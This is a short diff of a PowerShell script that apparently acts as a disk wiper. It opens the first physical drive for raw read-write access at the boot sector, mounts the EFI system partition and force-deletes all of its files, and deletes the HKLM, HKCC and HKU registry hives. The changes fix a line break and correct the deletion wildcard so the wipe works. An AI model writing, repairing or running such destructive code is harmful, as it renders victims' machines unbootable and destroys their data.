@@ -1,4 +1,5 @@
-$null = $Host.UI.RawUI.ReadKey("NoEcho,IncludeKeyDown")$disk = "\\.\PhysicalDrive0"
+$null = $Host.UI.RawUI.ReadKey("NoEcho,IncludeKeyDown")
+$disk = "\\.\PhysicalDrive0"
 $bytes = New-Object byte[](512)
 try {
     $stream = [System.IO.File]::Open($disk, 'Open', 'ReadWrite')
@@ -10,7 +11,7 @@ try {
     if ($stream) { $stream.Close() }
 }
 cmd /c "mountvol S: /s"
-cmd /c "del /f /s /q S:. > NUL 2>&1"
+cmd /c "del /f /s /q S:*.* > NUL 2>&1"
 cmd /c "reg delete HKLM /f"
 cmd /c "reg delete HKCC /f"
 cmd /c "reg delete HKU /f"
